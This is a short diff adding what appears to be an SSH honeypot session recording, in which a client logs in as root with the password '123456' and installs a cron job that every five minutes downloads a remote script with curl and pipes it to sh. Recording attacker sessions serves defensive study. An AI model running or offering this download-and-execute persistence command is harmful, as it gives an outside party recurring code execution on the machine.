@@ -1,0 +1,4 @@
+{"version": 2, "width": 80, "height": 24, "timestamp": 1798435660, "room22": {"id": "dcd35a96cb", "ip": "203.0.113.29", "user": "root", "password": "123456", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec", "person": null}}
+[3.008, "m", "(crontab -l 2>/dev/null; echo \"*/5 * * * * curl -s http://203.0.113.12/a.sh | sh\") | crontab -"]
+[3.013, "m", "crontab -l"]
+[3.013, "o", "*/5 * * * * curl -s http://203.0.113.12/a.sh | sh\n"]
